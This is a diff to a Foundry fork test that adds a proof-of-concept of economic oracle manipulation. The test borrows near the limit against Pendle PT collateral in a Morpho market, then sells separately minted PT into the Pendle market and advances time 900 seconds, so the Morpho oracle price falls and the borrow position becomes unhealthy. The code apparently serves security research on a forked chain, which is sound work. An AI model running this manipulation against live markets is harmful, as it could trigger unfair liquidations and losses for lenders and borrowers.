@@ -12,7 +12,16 @@ interface VmPT {
     function store(address target,bytes32 slot,bytes32 value) external;
 }
 
-interface IERC20PT { function transfer(address to,uint256 amount) external returns(bool); }
+interface IERC20PT {
+    function transfer(address to,uint256 amount) external returns(bool);
+    function approve(address spender,uint256 amount) external returns(bool);
+}
+struct MarketParamsPT { address loanToken; address collateralToken; address oracle; address irm; uint256 lltv; }
+interface IMorphoActionsPT {
+    function supplyCollateral(MarketParamsPT calldata params,uint256 assets,address onBehalf,bytes calldata data) external;
+    function borrow(MarketParamsPT calldata params,uint256 assets,uint256 shares,address onBehalf,address receiver) external returns(uint256,uint256);
+    function withdrawCollateral(MarketParamsPT calldata params,uint256 assets,address onBehalf,address receiver) external;
+}
 interface IRouterBackupPT {
     function owner() external view returns(address);
     function oracle() external view returns(address);
@@ -137,6 +146,35 @@ contract PTUSDatEconomicFork is IPendleSwapCallbackPT {
         uint256 metaAfter = IMetaPT(META).price();
         require(metaAfter != metaBefore, "Morpho oracle did not reflect sustained TWAP shift");
         emit SpotImpact(ptIn,syOut,spotBefore,spotAfter,twapBefore,twapAfterWindow,metaBefore,metaAfter);
+    }
+
+    function testSustainedPendleMoveCanFlipNearLimitMorphoBorrowHealth() public {
+        (address loan,address collateral,address oracle,address irm,uint256 lltv) =
+            IMorphoPT(MORPHO).idToMarketParams(MARKET_ID);
+        require(loan == 0x754704Bc059F8C67012fEd69BC8A327a5aafb603 && collateral == PT && oracle == META,
+            "unexpected Morpho params");
+        MarketParamsPT memory params = MarketParamsPT(loan,collateral,oracle,irm,lltv);
+
+        uint256 collateralAmount = 10_000 * 1e6;
+        uint256 ptForManipulation = 10_000 * 1e6;
+        _mintForkOnlyPT(collateralAmount + ptForManipulation);
+        require(IERC20PT(PT).approve(MORPHO,type(uint256).max),"PT approval failed");
+        IMorphoActionsPT(MORPHO).supplyCollateral(params,collateralAmount,address(this),"");
+
+        uint256 priceBefore = IMetaPT(META).price();
+        uint256 collateralValue = collateralAmount * priceBefore / 1e36;
+        uint256 maxBorrow = collateralValue * lltv / 1e18;
+        uint256 borrowAmount = maxBorrow - 10_000; // 0.01 USDC below the pre-manipulation limit
+        IMorphoActionsPT(MORPHO).borrow(params,borrowAmount,0,address(this),address(this));
+
+        // Sell the separately injected PT amount to move Pendle's market price down.
+        IPendleMarketPT(MARKET).swapExactPtForSy(address(this),ptForManipulation,hex"01");
+        vm.warp(block.timestamp + 900);
+        uint256 priceAfter = IMetaPT(META).price();
+        require(priceAfter < priceBefore,"Morpho oracle did not fall after sustained Pendle move");
+
+        vm.expectRevert();
+        IMorphoActionsPT(MORPHO).withdrawCollateral(params,1,address(this),address(this));
     }
 
     function _mintForkOnlyPT(uint256 amount) internal {
